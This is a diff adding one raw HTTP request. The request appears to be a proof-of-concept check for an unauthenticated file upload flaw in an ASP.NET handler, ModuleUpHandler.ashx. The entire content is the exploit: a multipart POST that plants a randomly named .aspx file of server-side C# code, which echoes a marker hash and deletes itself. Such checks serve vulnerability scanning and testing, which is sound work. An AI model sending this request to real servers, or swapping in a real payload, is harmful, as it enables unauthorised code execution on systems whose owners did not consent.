@@ -1,0 +1,13 @@
+POST /Page/upload/ModuleUpHandler.ashx HTTP/1.1
+Host: 
+User-Agent: Mozilla/5.0 (Windows NT 10.0; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/71.0.3578.98 Safari/537.36
+Content-Length: 369
+Content-Type: multipart/form-data; boundary=00content0boundary00
+Cookie: 
+Accept-Encoding: gzip
+
+--00content0boundary00
+Content-Disposition: form-data; name="file"; filename="uwimfllx.aspx"
+
+<%@ Page Language="C#" %><script runat="server">protected void Page_Load(object sender, EventArgs e){Response.Write("136928f8338842b6e34cd5805ffbc7b5");Response.Flush();System.IO.File.Delete(Server.MapPath(Request.Url.AbsolutePath)); }</script>
+--00content0boundary00--
